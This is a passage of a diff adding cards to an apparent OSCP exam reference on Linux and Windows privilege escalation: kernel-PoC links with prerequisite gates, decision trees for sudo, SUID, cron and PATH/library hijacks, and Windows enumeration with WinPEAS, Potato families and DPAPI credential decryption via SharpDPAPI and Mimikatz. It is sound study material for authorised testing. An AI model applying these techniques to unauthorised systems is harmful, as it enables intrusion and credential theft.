+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-43433" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-43433 ↗</a></li>
+</ul>
+</details>
+<details id="ref-12-29-kernel-exploit-decision-rule">
+<summary>⚗ 12.29 Kernel Exploit Decision Rule</summary>
+<p>Before compiling/running a kernel exploit:</p>
+<ul>
+<li>[ ] Exact kernel version confirmed</li>
+<li>[ ] Exact distro/build confirmed</li>
+<li>[ ] Architecture confirmed</li>
+<li>[ ] Required kernel feature present</li>
+<li>[ ] Required module present</li>
+<li>[ ] Exploit prerequisites satisfied</li>
+<li>[ ] Mitigations considered</li>
+<li>[ ] Public PoC/reproducer matches target</li>
+<li>[ ] Non-kernel paths already checked</li>
+<li>[ ] Recovery plan exists if the kernel crashes</li>
+</ul>
+<p><strong>Recovery plan (do this BEFORE running any kernel PoC):</strong> open a second shell / tmux session first so a crash does not strand you; save all proof gathered so far; note the exact kernel and distro build; only then run the PoC — and only with a way back (second session, saved evidence, known-good state). If the target crashes and you have no second shell, that machine's remaining time is lost.</p>
+<pre class="ref-code"><code class="language-bash"># Second session on KALI (tmux), before the PoC:
+command -v tmux &amp;&amp; tmux new -s exam2 || echo "no tmux — open a second terminal tab instead"
+# Inside tmux: Ctrl-b c opens a second window in the same session; Ctrl-b n/p switch.
+# Re-attach later: tmux attach -t exam2
+# The second shell must hold a LIVE second connection to the target (a second
+# reverse shell / SSH session), not just a second Kali terminal — a tmux window
+# alone does not survive the target crashing.</code></pre>
+<p><strong>OSCP rule:</strong> a reliable service/configuration privilege escalation is
+normally preferable to a fragile kernel exploit.</p>
+</details>
+<p><strong>Moved here from before 12.11:</strong> the cards below (12.3–12.9) are unverified kernel research. They sit after the kernel decision rule on purpose — do not start here.</p>
+<details id="ref-12-3-ghostlock-smb-availability-research">
+<summary>⚠ 12.3 GhostLock --- SMB Availability Research</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/kimd155/ghostlock" target="_blank" rel="noopener noreferrer">https://github.com/kimd155/ghostlock ↗</a></p>
+<p><strong>Classification note:</strong> GhostLock is not a Linux LPE CVE; it is SMB
+availability research. Preserved here as requested.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28) for the full unverified-research list.</p>
+</details>
+<details id="ref-12-4-dirtyfrag">
+<summary>⚠ 12.4 DirtyFrag</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/V4bel/dirtyfrag" target="_blank" rel="noopener noreferrer">https://github.com/V4bel/dirtyfrag ↗</a></p>
+<p>Preserved as a Linux kernel privilege-escalation research reference.
+Validate affected kernels and prerequisites.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28).</p>
+</details>
+<details id="ref-12-5-dirtyclone-cve-2026-43503">
+<summary>⚠ 12.5 DirtyClone --- CVE-2026-43503</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/entra1337/DirtyClone" target="_blank" rel="noopener noreferrer">https://github.com/entra1337/DirtyClone ↗</a></p>
+<p>Python PoC for Linux kernel LPE via page-cache corruption. Verify exact
+affected kernel/build and prerequisites.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Hard gate: exploitation requires <code>CAP_NET_ADMIN</code> to configure a loopback IPsec tunnel, and is blocked by AppArmor on Ubuntu 24.04+. Check first: <code>capsh --print | grep -i '^Current:'  # effective set, not the bounding set; unshare -Urn id</code> — if that fails, park it.</p>
+<pre class="ref-code"><code class="language-bash">capsh --print | grep -i '^Current:'  # effective set, not the bounding set
+unshare -Urn id
+# Expected outputs — read them correctly:
+#   Current: shows cap_net_admin in the EFFECTIVE set  → prerequisite present
+#   unshare -Urn id prints uid=0(root)             → user-NAMESPACE root ONLY
+# User-namespace root is NOT host root — this only proves the namespace
+# prerequisite. It does not prove the DirtyClone exploit works here.</code></pre>
+</details>
+<details id="ref-12-6-bad-epoll">
+<summary>⚠ 12.6 Bad-epoll</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/J-jaeyoung/bad-epoll" target="_blank" rel="noopener noreferrer">https://github.com/J-jaeyoung/bad-epoll ↗</a></p>
+<p>Preserved as a kernel exploitation research reference. Confirm affected
+versions and prerequisites.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28).</p>
+</details>
+<details id="ref-12-7-fragnesia">
+<summary>⚠ 12.7 Fragnesia</summary>
+<p>Reference:
+<a data-pre-exam-only href="https://github.com/v12-security/pocs/blob/main/fragnesia%2FREADME.md" target="_blank" rel="noopener noreferrer">https://github.com/v12-security/pocs/blob/main/fragnesia%2FREADME.md ↗</a></p>
+<p>Validate affected kernel versions, configuration and prerequisites.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (12.28).</p>
+</details>
+<details id="ref-12-8-ovswrap-cve-2026-64531">
+<summary>⚠ 12.8 OVSwrap --- CVE-2026-64531</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/HackSpeak/CVE-2026-64531" target="_blank" rel="noopener noreferrer">https://github.com/HackSpeak/CVE-2026-64531 ↗</a></p>
+<p>Linux kernel Open vSwitch LPE research PoC. Verify the required Open
+vSwitch/kernel functionality is present.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Gate first: <code>lsmod | grep openvswitch; unshare -Urn id</code> — exploitation needs an unprivileged user namespace and the OVS module/functionality present. The linked repo (<code>HackSpeak/CVE-2026-64531</code>) is not the discoverer's write-up — no primary source is given in this file, so treat the CVE as unverified until NVD/MSRC is checked.</p>
+<pre class="ref-code"><code class="language-bash"># lsmod misses OVS compiled INTO the kernel (not a loadable module) — fallback:
+grep -i openvswitch /boot/config-$(uname -r) 2&gt;/dev/null
+ls /sys/module/openvswitch 2&gt;/dev/null
+# If lsmod shows nothing AND both fallbacks show nothing, OVS is absent — park it.
+# If either fallback shows OVS, the lsmod-negative result was wrong — continue the gate.</code></pre>
+</details>
+<details id="ref-12-9-pack2theroot-cve-2026-41651">
+<summary>⚠ 12.9 Pack2TheRoot --- CVE-2026-41651</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/shibaaa204/Pack2TheRoot.git" target="_blank" rel="noopener noreferrer">https://github.com/shibaaa204/Pack2TheRoot.git ↗</a></p>
+<p>PackageKit LPE PoC. Verify the exact PackageKit version/configuration.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Same CVE as 12.23 — 12.23 is the canonical card; this card is a pointer only, not a second CVE. Gate: <code>pkcon --version</code> (affected PackageKit 1.0.2–1.3.4, fixed in 1.3.5); if 1.3.5 or higher, park it. See 12.23 for the NVD summary and 12.29 for the crash/recovery plan.</p>
+<pre class="ref-code"><code class="language-bash">pkcon --version | head -n 1
+# If the version is 1.3.5 or higher, park it — the CVE is fixed.
+# Second shell BEFORE any PoC attempt (the daemon can crash and strand you):
+command -v tmux &amp;&amp; tmux new -s second || echo "no tmux — open a second terminal tab instead"
+# In the second shell/session: save proof gathered so far, note the exact
+# PackageKit version, and only then run the PoC from the first shell.</code></pre>
+</details>
+<details id="ref-12-30-linux-privesc-decision-tree-60-second-pass">
+<summary>★ 12.30 Linux PrivEsc Decision Tree --- 60-Second Triage Pass (Baseline Only)</summary>
+<p><code>[LINUX:TREE]</code></p>
+<p><b>Canonical order = the unified 12-step desk order</b> (baseline → filesystem → automated → credentials → sudo → SUID/caps → scheduled → processes → writable → platform → re-enumerate → kernel). This 60-second pass follows that same order — time-box it: stop after ~60 s and park the rest; 12.31's trees are indexed by finding, not by sequence.</p>
+<pre class="ref-code"><code class="language-text">LOW PRIV USER
+    ↓
+Baseline (whoami / id / uname / listeners)
+    ↓
+Filesystem / software triage
+    ↓
+Credentials / SSH / history / configs
+    ↓
+Automated pass — SAVE + READ (linpeas/lse/pspy) — NOT part of the 60 s:
+linpeas alone runs for minutes and pspy is meant to run 60–120 s (see 12.12).
+Start it in parallel, keep doing the manual pass, and read its output after.
+    ↓
+sudo -l
+    ↓
+SUID/SGID
+    ↓
+Capabilities
+    ↓
+Cron + systemd timers
+    ↓
+Processes / local-only services
+    ↓
+Writable files/dirs
+    ↓
+PATH / library / module hijack
+    ↓
+NFS / mounts / Docker / LXC
+    ↓
+D-Bus / Polkit / PackageKit / snap
+    ↓
+Custom SUID/application
+    ↓
+Kernel/package CVE
+</code></pre>
+</details>
+<details id="ref-12-31-linux-practical-attack-trees-finding-validation-path">
+<summary>➜ 12.31 Linux Practical Attack Trees --- Finding → Validation → Path</summary>
+<p><code>[LINUX:TREE]</code></p>
+<p>Use these <strong>after the 60-second pass</strong>. The objective is to turn a promising enumeration result into a short, testable hypothesis instead of rereading the entire Linux section. The trees are indexed by finding; the canonical sequence is the unified 12-step desk order in 12.30.</p>
+<h3>Priority rule</h3>
+<pre class="ref-code"><code class="language-text">HIGH    = privileged execution + attacker-writable input + reliable trigger
+MEDIUM  = likely privileged execution but one prerequisite still unknown
+LOW     = version/CVE match only, noisy theory, or no confirmed trigger
+</code></pre>
+<h4>Tree A — <code>sudo -l</code> gives something interesting</h4>
+<pre class="ref-code"><code class="language-text">sudo -l
+  ↓
+Exact binary + allowed arguments + user/runas context
+  ↓
+NOPASSWD? SETENV? wildcard? user-controlled file/path?
+  ├─ Standard binary → check GTFOBins behavior for THIS sudo context
+  ├─ Script/interpreter → inspect script + imports + called commands
+  ├─ Service/package tool → identify privileged action it can invoke
+  └─ Restricted args → test whether paths/options can still be influenced
+  ↓
+Can controlled input reach a privileged execution primitive?
+  ├─ YES → validate with a harmless identity/read check first
+  └─ NO  → move on; do not force a sudo path that lacks control
+</code></pre>
+<p>Quick checks:</p>
+<pre class="ref-code"><code class="language-bash">sudo -l
+sudo -V | head
+command -V &lt;binary&gt;
+readlink -f "$(command -v &lt;binary&gt;)"
+</code></pre>
+<h4>Tree B — Known SUID/SGID binary</h4>
+<pre class="ref-code"><code class="language-text">find SUID/SGID
+  ↓
+Is binary expected on this distro?
+  ├─ YES → check known safe/escape behavior (GTFOBins/reference)
+  └─ NO  → treat as custom application → Tree C
+  ↓
+Does effective UID/GID survive the relevant operation?
+  ├─ YES → validate minimal privileged capability
+  └─ NO  → inspect wrapper/helper/dependencies instead
+</code></pre>
+<pre class="ref-code"><code class="language-bash">find / -perm /6000 -type f -ls 2&gt;/dev/null | tee /tmp/suid-sgid.txt  # one scan — derive SUID/SGID from it (12.14)
+ls -l /path/to/binary
+file /path/to/binary
+</code></pre>
+<h4>Tree C — Custom SUID / privileged custom binary</h4>
+<pre class="ref-code"><code class="language-text">CUSTOM SUID / ROOT-EXECUTED BINARY
+  ↓
+file + strings + help/output
+  ↓
+Trace execution where permitted
+  ├─ execs command WITHOUT absolute path → PATH hijack candidate
+  ├─ loads writable .so/module/plugin → library/module hijack candidate
+  ├─ reads writable config/template → configuration injection candidate
+  ├─ writes predictable temp/file → symlink/TOCTOU candidate
+  ├─ invokes shell/interpreter → inspect arguments/environment
+  └─ processes attacker-controlled file/input → inspect parser/command use
+  ↓
+Confirm ownership + write permission + privileged trigger
+  ↓
+Test the smallest controlled behavior
+  ↓
+If control is proven → use the matching technique; otherwise abandon branch
+</code></pre>
+<pre class="ref-code"><code class="language-bash">file /path/to/binary
+ls -la /path/to/binary
+strings -a /path/to/binary | less
+strings -a /path/to/binary | grep -Ei 'system|popen|exec|/bin/|\.so|conf|tmp|python|perl|sh '
+readelf -d /path/to/binary 2&gt;/dev/null | grep -E 'RPATH|RUNPATH|NEEDED'
+ldd /path/to/binary 2&gt;/dev/null
+# NOTE: strace/ltrace on a setuid binary is refused / drops privileges for
+# a low-priv user — trace only a non-setuid wrapper where permitted.
+</code></pre>
+<p><strong>Mental shortcut:</strong> <code>custom SUID → strings → trace → PATH/library/config/temp → permissions → trigger</code>.</p>
+<h4>Tree D — Linux capability on a binary</h4>
+<pre class="ref-code"><code class="language-text">getcap result
+  ↓
+Which capability?
+  ├─ cap_setuid            → can process change UID?
+  ├─ cap_dac_read_search   → can it read protected files?
+  ├─ cap_dac_override      → can it bypass file permission checks?
+  ├─ cap_sys_ptrace        → can it inspect a privileged process?
+  ├─ cap_sys_admin         → inspect exact binary functionality carefully
+  └─ other                 → read capability semantics before assuming impact
+  ↓
+Can THIS binary expose that capability through its normal features?
+  ├─ YES → validate a minimal capability-specific action
+  └─ NO  → capability exists but may not be useful
+</code></pre>
+<pre class="ref-code"><code class="language-bash">getcap -r /usr/bin /bin /usr/sbin /opt /usr/local 2&gt;/dev/null  # scoped — getcap -r / is the slowest command in this file
+getcap /path/to/binary
+capsh --print 2&gt;/dev/null
+</code></pre>
+<h4>Tree E — Root cron job / scheduled script</h4>
+<pre class="ref-code"><code class="language-text">ROOT CRON / PERIODIC PROCESS
+  ↓
+What exact command runs?
+  ↓
+Can I modify...
+  ├─ executed script/binary?       → direct privileged execution path
+  ├─ parent directory?             → replacement/symlink possibility
+  ├─ called relative command?      → PATH hijack possibility
+  ├─ wildcard-controlled directory?→ option/argument injection possibility
+  ├─ sourced config/environment?   → configuration/module path
+  └─ temp/output path?             → symlink/TOCTOU possibility
+  ↓
+Can I observe the trigger with pspy?
+  ├─ YES → verify cadence + executing UID + exact argv
+  └─ NO  → keep hypothesis tentative
+</code></pre>
+<pre class="ref-code"><code class="language-bash">cat /etc/crontab
+ls -la /etc/cron.d /etc/cron.* 2&gt;/dev/null
+crontab -l 2&gt;/dev/null
+ls -l /tmp/pspy* 2&gt;/dev/null || echo "pspy not downloaded — do 12.12 first (sha256sum -c SHA256SUMS)"
+/tmp/pspy -pf -i 1000  # 12.12 downloaded it as /tmp/pspy, not ./pspy64
+</code></pre>
+<h4>Tree F — systemd service/timer looks writable</h4>
+<pre class="ref-code"><code class="language-text">SYSTEMD FINDING
+  ↓
+systemctl cat &lt;unit&gt; + show properties
+  ↓
+Identify what root actually executes
+  ↓
+Can current user write...
+  ├─ unit file?             → unit configuration control
+  ├─ ExecStart target?      → executable/script control
+  ├─ EnvironmentFile?       → environment/argument control
+  ├─ WorkingDirectory?      → relative-path/module possibilities
+  ├─ referenced config?     → application-specific control
+  └─ parent directory?      → replacement/symlink possibility
+  ↓
+Can the unit be started/restarted OR is a timer already triggering it?
+  ├─ YES → HIGH priority; validate exact controlled input
+  └─ NO  → determine next natural trigger before modifying anything
+</code></pre>
+<pre class="ref-code"><code class="language-bash">systemctl cat &lt;unit&gt;
+systemctl show &lt;unit&gt; -p User -p Group -p ExecStart -p EnvironmentFiles -p WorkingDirectory
+systemctl status &lt;unit&gt;
+systemctl list-timers --all
+# Worked example — derive the paths from the unit instead of guessing them:
+systemctl show &lt;unit&gt; -p ExecStart -p EnvironmentFiles --value
+EXECSTART=$(systemctl show &lt;unit&gt; -p ExecStart --value)  # full value as printed — take the executable token from it (quoted on systemd ≥252; never awk-parse the unit file)
+ls -l "$EXECSTART" 2&gt;/dev/null
+namei -l "$EXECSTART" 2&gt;/dev/null
+# The paths above come from the unit's own ExecStart/EnvironmentFiles, never from a placeholder.
+</code></pre>
+<p><strong>Mental shortcut:</strong> <code>systemd → unit → target/config → writable? → privileged? → trigger?</code>.</p>
+<h4>Tree G — Relative command / PATH hijack candidate</h4>
+<pre class="ref-code"><code class="language-text">PRIVILEGED PROGRAM CALLS "tool" INSTEAD OF /full/path/tool
+  ↓
+What PATH does the privileged context use?
+  ↓
+Is a directory before the legitimate binary writable?
+  ├─ YES → candidate
+  └─ NO  → not a practical PATH hijack
+  ↓
+Can privileged program be triggered reliably?
+  ├─ YES → validate command resolution
+  └─ NO  → lower priority
+</code></pre>
+<pre class="ref-code"><code class="language-bash"># Filter to plausible executable names (lowercase tool names, no spaces/punct),
+# then resolve each against $PATH — the old regex matched nearly any word:
+strings /path/to/privileged-binary | grep -E '^[a-z][a-z0-9_.-]{1,30}$' | sort -u
+command -v &lt;candidate&gt;   # repeat per candidate — YOUR shell's PATH only; resolve against the privileged process's PATH (see 12.17)
+# NOTE: strace on a setuid binary is refused / drops privileges for a
+# low-priv user — trace only a non-setuid wrapper where permitted.
+printf '%s\n' "$PATH" | tr ':' '\n'
+namei -l /candidate/directory
+</code></pre>
+<p>Do <strong>not</strong> change PATH blindly. First prove the privileged process resolves a relative command through an attacker-writable directory.</p>
+<h4>Tree H — Shared library / language module / plugin hijack</h4>
+<pre class="ref-code"><code class="language-text">PRIVILEGED PROGRAM LOADS DEPENDENCY
+  ↓
+Native ELF or interpreter/runtime?
+  ├─ ELF → NEEDED / RPATH / RUNPATH / loader search
+  ├─ Python → imports + sys.path / PYTHONPATH + writable package/module
+  ├─ Perl/Ruby/Node/Java → equivalent library/module search path
+  └─ App plugin → plugin/config directory ownership
+  ↓
+Can user write a searched location or referenced dependency?
+  ↓
+Will privileged process load it during a reliable trigger?
+  ├─ YES → HIGH priority
+  └─ NO  → informational only
+</code></pre>
+<pre class="ref-code"><code class="language-bash">readelf -d /path/to/binary | grep -E 'RPATH|RUNPATH|NEEDED'
+ldd /path/to/binary
+find /home /tmp /var/tmp /opt -xdev -type d -writable 2&gt;/dev/null | head -100  # scoped — find / with no -xdev walks /proc, /sys and mounts
+python3 -c 'import sys; print("\n".join(sys.path))' 2&gt;/dev/null
+</code></pre>
+<h4>Tree I — Writable root-owned script/configuration</h4>
+<pre class="ref-code"><code class="language-text">WRITABLE FILE FOUND
+  ↓
+Who consumes it?
+  ↓
+Does a privileged process actually execute/read it?
+  ├─ NO → probably noise
+  └─ YES
+       ↓
+When/how is it triggered?
+       ↓
+Can one controlled value alter command/module/file behavior?
+       ├─ YES → validate minimal effect
+       └─ NO  → inspect downstream dependencies instead
+</code></pre>
+<pre class="ref-code"><code class="language-bash">ls -la /path/to/file
+namei -l /path/to/file
+ps auxww | grep -F '/path/to/file'
+grep -R -F '/path/to/file' /etc/systemd /etc/cron* /etc/init.d 2&gt;/dev/null
+</code></pre>
+<h4>Tree J — Docker / LXC / LXD / host-resource control</h4>
+<pre class="ref-code"><code class="language-text">CONTAINER / GROUP MEMBERSHIP
+  ↓
+What host resource is exposed?
+  ├─ docker.sock / docker group
+  ├─ privileged container
+  ├─ host filesystem mount
+  ├─ host PID namespace
+  ├─ powerful capabilities
+  └─ LXC/LXD management socket/group
+  ↓
+Can current identity ask the runtime to access host-controlled resources?
+  ├─ YES → treat as host privilege boundary issue
+  └─ NO  → being "inside Docker" alone is not escalation
+</code></pre>
+<pre class="ref-code"><code class="language-bash">id
+ls -l /var/run/docker.sock 2&gt;/dev/null
+docker info 2&gt;/dev/null
+docker ps 2&gt;/dev/null
+cat /proc/1/cgroup
+findmnt
+cat /proc/self/status | grep '^Cap'
+</code></pre>
+<h4>Tree K — NFS <code>no_root_squash</code> / network filesystem</h4>
+<pre class="ref-code"><code class="language-text">NFS EXPORT
+  ↓
+Export writable from attacker-controlled client?
+  ↓
+no_root_squash or equivalent trust weakness?
+  ↓
+UID/GID semantics understood?
+  ↓
+Can a privileged-owned file/permission be created on the export?
+  ├─ YES → strong escalation candidate
+  └─ NO  → ordinary writable share only
+</code></pre>
+<pre class="ref-code"><code class="language-bash">cat /etc/exports 2&gt;/dev/null
+mount | grep -Ei 'nfs|cifs'
+findmnt -t nfs,nfs4,cifs
+</code></pre>
+<h4>Tree L — Kernel/package exploit: last resort</h4>
+<pre class="ref-code"><code class="language-text">VERSION MATCH
+  ↓
+Exact distro build + package/kernel revision
+  ↓
+Architecture + required config/module/feature
+  ↓
+Exploit prerequisite reachable as current user?
+  ↓
+Mitigations/backports checked?
+  ↓
+Public reproducer matches target?
+  ├─ YES → consider only after stable config/service paths
+  └─ NO  → discard version-only match
+</code></pre>
+<h3>Linux 10-second "worth pursuing?" test</h3>
+<p>For any candidate, answer these four questions:</p>
+<pre class="ref-code"><code class="language-text">1. What privileged process/user performs the action?
+2. What exact input/file/path do I control?
+3. What causes the privileged process to consume my input?
+4. What minimal test proves the control without breaking the host?
+</code></pre>
+<p>If you cannot answer <strong>1–3</strong>, keep enumerating instead of exploiting.</p>
+</details>
+<hr/>
+<details id="ref-13-1-automated-tools-run-these-first">
+<summary>⚙ 13.1 Automated Tools --- Run These First</summary>
+<pre class="ref-code"><code class="language-powershell"># ARCH CHECK FIRST — before running any binary (a 32-bit target gets the wrong
+# binary if you run winpeasx64.exe first and read this note afterwards):
+[System.Environment]::Is64BitOperatingSystem   # True = 64-bit, use winpeasx64.exe; False = 32-bit, use winpeasx86.exe
+cd C:\Users\Public  # writable dir FIRST — a reverse shell often starts in System32, where the PrivescCheck report write fails silently
+# TRANSFER + HASH FIRST — none of these tools is in the cwd on a fresh shell.
+# Transfer each from Kali (§15.2), record sha256sum on Kali, and verify on the
+# target with Get-FileHash before executing anything:
+#   Get-FileHash .\winpeasx64.exe -Algorithm SHA256   # (repeat per tool)
+.\winpeasx64.exe -a -e | Tee-Object winpeas.txt
+.\Seatbelt.exe -group=all &gt; seatbelt.txt
+.\SharpUp.exe audit &gt; sharpup.txt
+powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"
+dir PrivescCheck-*  # prove the report landed — no files here means the write failed, not "nothing found"
+# PrivescCheck writes its report files (PrivescCheck-*.txt / *.html) into the
+# CURRENT directory — note the cwd, or the report is "lost" in an unknown folder.
+.\Watson.exe &gt; watson.txt
+
+whoami /all
+whoami /priv
+whoami /groups
+systeminfo
+ipconfig /all
+route print
+netstat -ano
+tasklist /svc
+schtasks /query /fo LIST /v
+net user
+net localgroup administrators
+</code></pre>
+<p>Architecture was already checked at the top of this block — <code>winpeasx64.exe</code> on 64-bit, <code>winpeasx86.exe</code> on 32-bit. In a non-interactive reverse shell, output that is not redirected scrolls past and cannot be re-read — every tool above saves its output (see the <code>&gt; *.txt</code> / <code>Tee-Object</code> redirections).</p>
+<pre class="ref-code"><code class="language-text">AccessChk
+Process Explorer (GUI only — needs an interactive session)
+Procmon (GUI only — needs an interactive session; the Procmon steps live in 13.9/13.21)
+LOLBAS
+SharpDPAPI
+</code></pre>
+</details>
+<details id="ref-13-2-services-acl-binary-registry-path">
+<summary>🛠️ 13.2 Services --- ACL + Binary + Registry + Path</summary>
+<blockquote>
+<p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p>
+</blockquote>
+<p><code>[WIN:SERVICE]</code></p>
+<pre class="ref-code"><code class="language-powershell"># Unfiltered, this dumps EVERY service — exclude the two known-low accounts
+# (LocalService/NetworkService) and inspect the rest; named service/admin
+# accounts (svc_backup, DOMAIN\svc) are the ones that often own the flaw:
+Get-CimInstance Win32_Service | Where-Object {$_.StartName -notmatch 'LocalService|NetworkService'} |
+  Select Name,StartMode,State,StartName,PathName
+Get-CimInstance Win32_Service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' '} |
+  Select Name,PathName,StartName
+# Validate permissions with AccessChk here (not only in 13.17):
+.\accesschk.exe /accepteula -uwcqv "Authenticated Users" &lt;SERVICE&gt; &gt; accesschk-svc.txt
+.\accesschk.exe /accepteula -uwcqv "Authenticated Users" * &gt; accesschk-all.txt
+
+sc.exe query
+sc.exe qc &lt;SERVICE&gt;
+</code></pre>
+<p>Check:</p>
+<ul>
+<li>[ ] Unquoted service path</li>
+<li>[ ] Writable executable</li>
+<li>[ ] Writable parent directory</li>
+<li>[ ] Weak service ACL</li>
+<li>[ ] Weak registry ACL</li>
+<li>[ ] Change-config/start permissions</li>
+<li>[ ] SYSTEM service account</li>
+<li>[ ] DLL/module dependencies</li>
+</ul>
+<p>Use AccessChk to validate permissions rather than relying only on
+WinPEAS.</p>
+</details>
+<details id="ref-13-3-scheduled-tasks-autoruns">
+<summary>📋 13.3 Scheduled Tasks &amp; Autoruns</summary>
+<blockquote>
+<p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ when SYSTEM/high-privileged target is writable · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p>
+</blockquote>
+<p><code>[WIN:TASK]</code></p>
+<pre class="ref-code"><code class="language-cmd"># Unfiltered, schtasks dumps EVERY task verbosely — filter for SYSTEM tasks:
+Get-ScheduledTask | Where-Object {$_.Principal.UserId -notlike "*$env:USERNAME"} |  # tasks NOT running as you — service accounts included
+  Select-Object TaskName,TaskPath,State,@{n='RunAs';e={$_.Principal.UserId}}
+schtasks /query /fo LIST /v
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+# Autoruns the old block missed — RunOnce, RunServices, Winlogon:
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
+reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Shell
+</code></pre>
+<p>Check:</p>
+<ul>
+<li>[ ] SYSTEM task</li>
+<li>[ ] Writable executable/script</li>
+<li>[ ] Writable working directory</li>
+<li>[ ] DLL/module load</li>
+<li>[ ] User-controlled arguments</li>
+<li>[ ] Startup/logon trigger</li>
+<li>[ ] Registry autorun binary writable</li>
+</ul>
+</details>
+<details id="ref-13-4-token-impersonation-potato-decision-tree">
+<summary>POTATO 13.4 Token Impersonation / Potato Decision Tree</summary>
+<blockquote>
+<p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ when prerequisites match · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p>
+</blockquote>
+<p><code>[WIN:SEIMPERSONATE]</code></p>
+<pre class="ref-code"><code class="language-cmd">whoami /priv
+whoami /groups
+# Prerequisite checks the tree asks about — run them HERE, before choosing:
+sc query Spooler   # must be running for PrintSpoofer (see 13.19)
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version"   # build decides the family
+# Spooler stopped + SeImpersonate → GodPotato/RoguePotato/SweetPotato, not PrintSpoofer.
+# No usable RPC/service trigger → privilege alone is not enough; move on.
+</code></pre>
+<p>If relevant:</p>
+<pre class="ref-code"><code class="language-text">SeImpersonatePrivilege
+SeAssignPrimaryTokenPrivilege
+        ↓
+Windows build
+        ↓
+Service/RPC prerequisites
+        ↓
+Select compatible technique
+</code></pre>
+<p>Know the families:</p>
+<pre class="ref-code"><code class="language-text">GodPotato     — invocations in 13.19 (Windows 2012+, SeImpersonate)
+PrintSpoofer  — invocations in 13.19 (Win10/2016/2019, Spooler running)
+RoguePotato   — invocations in 13.19 (Win10 1809+/2019, OXID resolver)
+JuicyPotato   — invocations in 13.19 (older than Win10 1809, per-build CLSID)
+SweetPotato   — invocations in 13.19 (combined EfsRpc and others)
+# Build → family: 14393 (2016) → PrintSpoofer/Juicy; 17763 (1809) → RoguePotato; 19041–19045 (2004–22H2) → RoguePotato; 20348 (2022) → GodPotato/SweetPotato.
+</code></pre>
+<p>Do not assume one Potato works on every Windows release.</p>
+</details>
+<details id="ref-13-5-named-pipes-ipc">
+<summary>🔌 13.5 Named Pipes / IPC</summary>
+<p><code>[WIN:PIPE]</code></p>
+<pre class="ref-code"><code class="language-cmd">dir \\.\pipe\
+</code></pre>
+<p>PowerShell:</p>
+<pre class="ref-code"><code class="language-powershell">Get-ChildItem \\.\pipe\
+</code></pre>
+<p>Investigate:</p>
+<ul>
+<li>[ ] Pipe name</li>
+<li>[ ] Owning process</li>
+<li>[ ] Security descriptor</li>
+<li>[ ] Client/server role</li>
+<li>[ ] Impersonation</li>
+<li>[ ] Privileged service account</li>
+<li>[ ] Triggerable privileged operation</li>
+</ul>
+<p>Use Procmon/Process Explorer to correlate pipe activity with processes. Pipe NAME alone cannot prove a privesc path — correlate before claiming a finding:</p>
+<pre class="ref-code"><code class="language-powershell"># Correlate each interesting pipe with its owning process and security descriptor:
+# Sysinternals PipeList (pipelist.exe) shows pipe name + instances; handle.exe
+# maps a pipe to its owning PID; Process Explorer shows the pipe's process.
+# Without one of those, record the pipe name as "listed only — owner/PID/SD unknown".
+handle.exe -a 2&gt;$null | Select-String '\\.\pipe\'  # no -p PID: lists ALL pipes with their PIDs, then filter
+Get-Process | Select-Object Id,ProcessName,Path | Sort-Object ProcessName
+# A pipe is only a candidate when you can state: owning process + its account +
+# security descriptor + client/server role + impersonation behaviour.</code></pre>
+</details>
+<details id="ref-13-6-dpapi-credential-stores">
+<summary>🔑 13.6 DPAPI / Credential Stores</summary>
+<blockquote>
+<p>✅ <strong>EXAM-COMPATIBLE MANUAL ENUMERATION</strong> · △ context-dependent · <code>[REQ:LOCAL_SHELL]</code></p>
+</blockquote>
+<p><code>[WIN:DPAPI]</code></p>
+<p>Inspect:</p>
+<pre class="ref-code"><code class="language-text">Credential Manager
+Windows Credential Files
+DPAPI masterkeys
+Browser credential stores
+Saved RDP credentials
+Application secrets
+Certificates/private keys
+</code></pre>
+<p>Tools to know:</p>
+<pre class="ref-code"><code class="language-text">SharpDPAPI
+Mimikatz dpapi::
+Seatbelt
+</code></pre>
+<pre class="ref-code"><code class="language-powershell"># One SharpDPAPI invocation (prerequisite: a credential blob + the matching
+# masterkey/user-or-machine context from the triage above; a blob alone is not
+# decryptable — see the DPAPI relationship note below):
+SharpDPAPI.exe credentials /unprotect
+# Mimikatz equivalent (inside Mimikatz, after privilege::debug where required):
